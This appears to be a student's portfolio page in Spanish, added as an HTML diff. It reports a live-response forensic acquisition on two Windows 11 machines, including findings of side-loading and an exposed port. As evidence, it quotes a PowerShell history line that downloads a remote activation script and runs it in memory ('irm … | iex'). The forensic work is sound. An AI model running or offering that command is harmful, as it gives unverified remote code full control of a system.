@@ -1,0 +1,324 @@
+<!DOCTYPE html>
+<html lang="es" data-base="../">
+
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+  <!-- =========================
+       EDITAR: TÍTULO Y DESCRIPCIÓN
+  ========================= -->
+  <title>Actividad 19 – Los primeros minutos cuentan | Monica Lopez</title>
+  <meta name="description" content="Actividad 19 del Parcial 3 de CNO IV – Seguridad Informática: adquisición de evidencia en caliente (live response) con cmd y PowerShell sobre dos equipos Windows 11.">
+  <meta name="author" content="Monica Isabel Lopez Alcocer">
+
+  <link href="../assets/img/favicon.png" rel="icon">
+  <link href="../assets/img/apple-touch-icon.png" rel="apple-touch-icon">
+
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Fraunces:opsz,wght@9..144,400..700&family=Cormorant+Garamond:ital,wght@0,400;0,600;1,400&family=Nunito+Sans:opsz,wght@6..12,300..800&display=swap" rel="stylesheet">
+
+  <link href="../assets/vendor/bootstrap-icons/bootstrap-icons.css" rel="stylesheet">
+  <link href="../assets/vendor/aos/aos.css" rel="stylesheet">
+  <link href="../assets/vendor/glightbox/css/glightbox.min.css" rel="stylesheet">
+
+  <link href="../assets/css/grimorio.css" rel="stylesheet">
+</head>
+
+<body class="pagina">
+
+  <div class="fondo-magico" aria-hidden="true"></div>
+  <a class="salto-contenido" href="#contenido-principal">Saltar al contenido</a>
+
+  <div id="topbar-container"></div>
+  <div id="sidebar-container"></div>
+
+  <div class="contenido">
+    <main id="contenido-principal" tabindex="-1">
+
+      <header class="cabecera-pagina">
+        <div class="contenedor">
+          <span class="eyebrow">Parcial 3 · Actividad 19</span>
+          <h1>Los primeros minutos cuentan</h1>
+          <p class="subtitulo">Adquisición de evidencia en caliente (live response) con cmd y PowerShell</p>
+
+          <nav class="rastro rastro-centrado" aria-label="Ruta de navegación">
+            <ol>
+              <li><a href="../index.html">Inicio</a></li>
+              <li><a href="../parcial3.html">Parcial 3</a></li>
+              <li><span aria-current="page">Actividad 19</span></li>
+            </ol>
+          </nav>
+        </div>
+      </header>
+
+      <div class="contenedor">
+        <div class="actividad-layout">
+
+          <div class="actividad-principal">
+
+            <section class="seccion-actividad" id="introduccion" data-aos="fade-up">
+              <h2>Introducción</h2>
+              <p class="capitular">
+                Como primer respondiente ante un sistema Windows encendido, apagarlo destruiría la información que
+                solo existe en memoria: procesos, conexiones, sesiones, caché DNS o historial de consola. Por eso se
+                realizó una <strong>adquisición en caliente (live response)</strong> con 20 comandos nativos de
+                <strong>cmd</strong> y <strong>PowerShell</strong>, siguiendo el orden de volatilidad (RFC 3227) y
+                documentando cada resultado, sobre dos equipos distintos: <strong>JACOBSANTIAGO</strong> (Equipo A)
+                y <strong>IMKILIAN</strong> (Equipo B).
+              </p>
+            </section>
+
+            <section class="seccion-actividad" id="objetivo" data-aos="fade-up">
+              <h2>Objetivo</h2>
+              <p>
+                Adquirir evidencia volátil y de configuración de dos equipos Windows 11 con comandos de consulta
+                (sin alterar el sistema), contrastando cmd y PowerShell en cada paso, para identificar procesos,
+                servicios, sesiones, conexiones de red y mecanismos de persistencia, y reconocer posibles indicios
+                de actividad maliciosa.
+              </p>
+            </section>
+
+            <section class="seccion-actividad" id="servicios" data-aos="fade-up">
+              <h2>Servicios: cmd vs PowerShell</h2>
+              <p>
+                <code>Get-Service</code> y <code>sc query</code> consultan lo mismo, pero con un alcance distinto:
+                PowerShell incluye los servicios <strong>detenidos</strong>, mientras <code>sc query</code> solo
+                muestra por omisión los <strong>activos</strong> (requiere <code>state= all</code> para ver todos).
+                Quien use solo <code>sc query</code> sin ese parámetro podría no ver un servicio malicioso instalado
+                pero detenido, que arrancaría en el siguiente reinicio.
+              </p>
+              <figure class="evidencia">
+                <a href="../assets/img/evidencias/parcial3/act19-captura-3.png" class="glightbox" data-gallery="act19"
+                  data-title="Captura 3" data-description="Get-Service (izquierda) y sc query (derecha)">
+                  <img src="../assets/img/evidencias/parcial3/act19-captura-3.png" alt="Comparación entre Get-Service en PowerShell y sc query en cmd" loading="lazy">
+                </a>
+                <figcaption>Get-Service muestra también los servicios detenidos; sc query solo los activos por omisión</figcaption>
+              </figure>
+            </section>
+
+            <section class="seccion-actividad" id="cuentas" data-aos="fade-up">
+              <h2>Cuentas de usuario (Equipo B)</h2>
+              <p>
+                El historial de inicios de sesión se contrastó con <code>NetUsers.exe</code> (que dio un falso
+                negativo, por estar diseñado para Windows NT/2000), <code>Get-LocalUser</code> y <code>net user</code>.
+              </p>
+              <figure class="evidencia">
+                <a href="../assets/img/evidencias/parcial3/act19-captura-5.png" class="glightbox" data-gallery="act19"
+                  data-title="Captura 5" data-description="Historial de usuarios: Get-LocalUser y net user Monica">
+                  <img src="../assets/img/evidencias/parcial3/act19-captura-5.png" alt="Get-LocalUser y net user Monica mostrando la única cuenta habilitada y sus grupos" loading="lazy">
+                </a>
+                <figcaption>De cinco cuentas, solo Monica está habilitada, y pertenece al grupo Administradores</figcaption>
+              </figure>
+              <p>
+                El riesgo no es la cuenta en sí, sino que sea la <strong>única cuenta de uso diario</strong> y
+                además tenga privilegios de administrador: cualquier programa que ella ejecute con elevación
+                obtiene control total del equipo.
+              </p>
+            </section>
+
+            <section class="seccion-actividad" id="red" data-aos="fade-up">
+              <h2>Conexiones y puertos expuestos</h2>
+              <p>
+                <code>netstat -anob</code>, ejecutado como administrador, asocia cada puerto en escucha con su
+                proceso. La mayoría pertenece a servicios legítimos de Windows, pero un puerto destaca sobre los
+                demás.
+              </p>
+              <figure class="evidencia">
+                <a href="../assets/img/evidencias/parcial3/act19-captura-10.png" class="glightbox" data-gallery="act19"
+                  data-title="Captura 10" data-description="netstat -anob: python.exe escuchando en 0.0.0.0:8794">
+                  <img src="../assets/img/evidencias/parcial3/act19-captura-10.png" alt="netstat -anob mostrando python.exe escuchando en el puerto 8794 de todas las interfaces" loading="lazy">
+                </a>
+                <figcaption>netstat -anob: python.exe (PID 21264) escucha en el puerto 8794, accesible desde cualquier equipo de la red local</figcaption>
+              </figure>
+              <p>
+                Ese puerto, abierto en <code>0.0.0.0</code> (todas las interfaces), es coherente con el entorno de
+                desarrollo instalado, pero debe identificarse qué script lo abrió antes de descartarlo como riesgo.
+              </p>
+            </section>
+
+            <section class="seccion-actividad" id="hallazgo-critico" data-aos="fade-up">
+              <h2>El hallazgo de mayor riesgo: ejecución remota en memoria</h2>
+              <p>
+                El historial persistente de PowerShell (<code>PSReadLine</code>) conserva comandos de sesiones
+                anteriores, sin fecha. Entre instalaciones normales de herramientas de desarrollo (Git, Python,
+                Docker, Node.js) aparece una línea que destaca sobre todas las demás.
+              </p>
+              <figure class="evidencia">
+                <a href="../assets/img/evidencias/parcial3/act19-captura-14.png" class="glightbox" data-gallery="act19"
+                  data-title="Captura 14" data-description="Historial de PSReadLine: irm https://get.activated.win | iex">
+                  <img src="../assets/img/evidencias/parcial3/act19-captura-14.png" alt="Historial de PSReadLine mostrando el comando irm https://get.activated.win | iex" loading="lazy">
+                </a>
+                <figcaption>PSReadLine: el historial conserva el comando irm https://get.activated.win | iex</figcaption>
+              </figure>
+              <p>
+                <code>irm https://get.activated.win | iex</code> descarga un script remoto y lo <strong>ejecuta
+                directamente en memoria</strong>, sin guardarlo ni revisarlo: es el mismo patrón que usan los
+                cargadores de malware (MITRE ATT&amp;CK T1059.001). El dominio corresponde a un script no oficial de
+                activación de Windows. No prueba por sí mismo una infección, pero en una sesión administrativa
+                otorga a código de terceros control total del equipo, y es el <strong>indicio de mayor riesgo</strong>
+                de toda la adquisición.
+              </p>
+            </section>
+
+            <section class="seccion-actividad" id="persistencia" data-aos="fade-up">
+              <h2>Persistencia: una tarea programada sospechosa</h2>
+              <p>
+                Las tareas programadas sobreviven a reinicios y son un mecanismo de persistencia frecuente (MITRE
+                ATT&amp;CK T1053.005). <code>schtasks /query /v</code> mostró una tarea fuera de la carpeta del
+                sistema.
+              </p>
+              <figure class="evidencia">
+                <a href="../assets/img/evidencias/parcial3/act19-captura-18.png" class="glightbox" data-gallery="act19"
+                  data-title="Captura 18" data-description="schtasks /v: tarea \copy_dlc_unlocker">
+                  <img src="../assets/img/evidencias/parcial3/act19-captura-18.png" alt="Detalle de la tarea programada copy_dlc_unlocker que copia version.dll a la carpeta de EA Desktop" loading="lazy">
+                </a>
+                <figcaption>La tarea \copy_dlc_unlocker copia un version.dll a la carpeta de EA Desktop</figcaption>
+              </figure>
+              <p>
+                Colocar un <code>version.dll</code> junto a un ejecutable para que este lo cargue en lugar de la
+                biblioteca del sistema es la técnica de <strong>carga lateral de DLL</strong> (DLL side-loading,
+                T1574.002); el nombre de la tarea sugiere una herramienta para desbloquear contenido de pago. Aún
+                no se ha ejecutado, pero debe obtenerse el hash del DLL y analizarse antes de descartarla.
+              </p>
+            </section>
+
+            <section class="seccion-actividad" id="identidad" data-aos="fade-up">
+              <h2>Identidad del equipo</h2>
+              <p>
+                <code>systeminfo</code> resume host, sistema, fechas y hardware en un solo comando.
+              </p>
+              <figure class="evidencia">
+                <a href="../assets/img/evidencias/parcial3/act19-captura-17.png" class="glightbox" data-gallery="act19"
+                  data-title="Captura 17" data-description="systeminfo: identidad del equipo IMKILIAN">
+                  <img src="../assets/img/evidencias/parcial3/act19-captura-17.png" alt="Salida de systeminfo mostrando el nombre de host IMKILIAN, Windows 11 Pro y la zona horaria de Ciudad de México" loading="lazy">
+                </a>
+                <figcaption>systeminfo: IMKILIAN, Windows 11 Pro, instalado el 15/11/2025, zona horaria UTC-6 Ciudad de México</figcaption>
+              </figure>
+            </section>
+
+            <section class="seccion-actividad" id="analisis" data-aos="fade-up">
+              <h2>Indicios de actividad maliciosa</h2>
+              <table>
+                <thead>
+                  <tr><th>Observación</th><th>Valoración</th></tr>
+                </thead>
+                <tbody>
+                  <tr><td>irm get.activated.win | iex en el historial (Equipo B)</td><td><strong>Alto:</strong> ejecución de código remoto sin verificar</td></tr>
+                  <tr><td>Tarea \copy_dlc_unlocker copia version.dll (Equipo B)</td><td><strong>Medio-alto:</strong> carga lateral de DLL; no ejecutada</td></tr>
+                  <tr><td>python.exe escuchando en 0.0.0.0:8794 (Equipo B)</td><td><strong>Medio:</strong> servicio expuesto a la red local</td></tr>
+                  <tr><td>Cuenta diaria con privilegios de administrador (Equipo B)</td><td><strong>Medio:</strong> amplifica el impacto de cualquier ejecución</td></tr>
+                  <tr><td>445/139 en escucha y recursos C$, D$, ADMIN$</td><td>Bajo: configuración predeterminada</td></tr>
+                  <tr><td>Conexiones HTTPS a Microsoft, Google, Meta, Anthropic (Equipo A)</td><td>Sin indicio: coherentes con apps abiertas</td></tr>
+                  <tr><td>Secure System y LsaIso.exe activos (Equipo A)</td><td>Favorable: Credential Guard activo</td></tr>
+                </tbody>
+              </table>
+              <p>
+                En el <strong>equipo A</strong> no se encontraron indicios: procesos legítimos con Credential Guard
+                activo, ninguna sesión remota y conexiones coherentes con las aplicaciones en uso. En el
+                <strong>equipo B</strong> tampoco hay una infección confirmada, pero sí tres prácticas de alto
+                riesgo que son exactamente los vectores que aprovecharía un atacante: un script remoto ejecutado en
+                memoria con privilegios, una tarea que reemplaza una DLL en software de terceros, y un proceso de
+                Python expuesto a la red.
+              </p>
+            </section>
+
+            <section class="seccion-actividad" id="aprendizajes" data-aos="fade-up">
+              <h2>Aprendizajes obtenidos</h2>
+              <ul class="lista-objetivos">
+                <li>Aprendí a aplicar el orden de volatilidad (RFC 3227): capturar primero lo que desaparece antes (hora, procesos, red, sesiones) y al final lo más estable (logs, archivos), sin ejecutar comandos que alteren el sistema bajo análisis.</li>
+                <li>Reforcé que ninguna herramienta es fuente única: NetUsers dio falsos negativos en ambos equipos, y cada resultado se corroboró con un segundo comando (cmd y PowerShell).</li>
+                <li>Comprendí que un indicio aislado (un puerto abierto, una tarea programada) no prueba una infección, pero el patrón de varios indicios de riesgo juntos sí define las prioridades de una investigación real.</li>
+              </ul>
+            </section>
+
+            <section class="seccion-actividad" id="conclusion" data-aos="fade-up">
+              <h2>Conclusión</h2>
+              <blockquote class="quote">
+                Los primeros minutos frente a un equipo comprometido definen qué evidencia se conserva. En esta
+                práctica se adquirió en caliente la evidencia volátil y de configuración de dos equipos con Windows
+                11: en JACOBSANTIAGO no se hallaron indicios maliciosos, mientras que en IMKILIAN aparecieron tres
+                hallazgos que merecen investigación: un script remoto ejecutado en memoria, una tarea que coloca un
+                version.dll en software de terceros y un proceso de Python expuesto a la red local. La comparación
+                entre cmd y PowerShell confirmó que conviene combinar ambos y corroborar cada resultado, porque la
+                credibilidad de la evidencia depende de poder explicar qué se ejecutó, dónde, cuándo y con qué
+                resultado.
+              </blockquote>
+            </section>
+
+            <nav data-nav-actividad data-parcial="3" data-actividad="19" aria-label="Navegación entre actividades"></nav>
+
+          </div>
+
+          <aside class="actividad-lateral">
+
+            <div class="ficha-lateral">
+              <h2>Datos de la actividad</h2>
+              <ul class="lista-datos">
+                <li>
+                  <span class="etiqueta">Materia</span>
+                  <span class="valor">CNO IV · Programación WAP</span>
+                </li>
+                <li>
+                  <span class="etiqueta">Tema</span>
+                  <span class="valor">Live response · cmd y PowerShell</span>
+                </li>
+                <li>
+                  <span class="etiqueta">Equipos</span>
+                  <span class="valor">JACOBSANTIAGO (A) · IMKILIAN (B)</span>
+                </li>
+                <li>
+                  <span class="etiqueta">Entregable</span>
+                  <span class="valor">Informe de adquisición (PDF)</span>
+                </li>
+              </ul>
+            </div>
+
+            <nav class="ficha-lateral indice-pagina" data-indice aria-label="Índice de la página">
+              <h2>En esta página</h2>
+              <ol>
+                <li><a href="#introduccion">Introducción</a></li>
+                <li><a href="#servicios">Servicios: cmd vs PowerShell</a></li>
+                <li><a href="#cuentas">Cuentas de usuario</a></li>
+                <li><a href="#red">Conexiones y puertos</a></li>
+                <li><a href="#hallazgo-critico">Hallazgo de mayor riesgo</a></li>
+                <li><a href="#persistencia">Persistencia sospechosa</a></li>
+                <li><a href="#analisis">Indicios maliciosos</a></li>
+                <li><a href="#conclusion">Conclusión</a></li>
+              </ol>
+            </nav>
+
+            <div class="ficha-lateral tarjeta-descarga">
+              <span class="icono-pdf" aria-hidden="true"><i class="bi bi-file-earmark-text"></i></span>
+              <h3>PDF de la actividad</h3>
+
+              <a class="boton" href="../assets/pdf/parcial3/Act19.pdf" download>
+                <i class="bi bi-download" aria-hidden="true"></i>
+                Descargar PDF
+              </a>
+            </div>
+
+          </aside>
+
+        </div>
+      </div>
+
+    </main>
+
+    <div id="footer-container"></div>
+  </div>
+
+  <a href="#" id="subir" class="subir" aria-label="Volver arriba">
+    <i class="bi bi-arrow-up-short" aria-hidden="true"></i>
+  </a>
+
+  <script src="../assets/vendor/aos/aos.js"></script>
+  <script src="../assets/vendor/glightbox/js/glightbox.min.js"></script>
+  <script src="../assets/js/portafolio-data.js"></script>
+  <script src="../assets/js/site.js"></script>
+  <script src="../assets/js/vendor-fallback.js"></script>
+
+</body>
+
+</html>
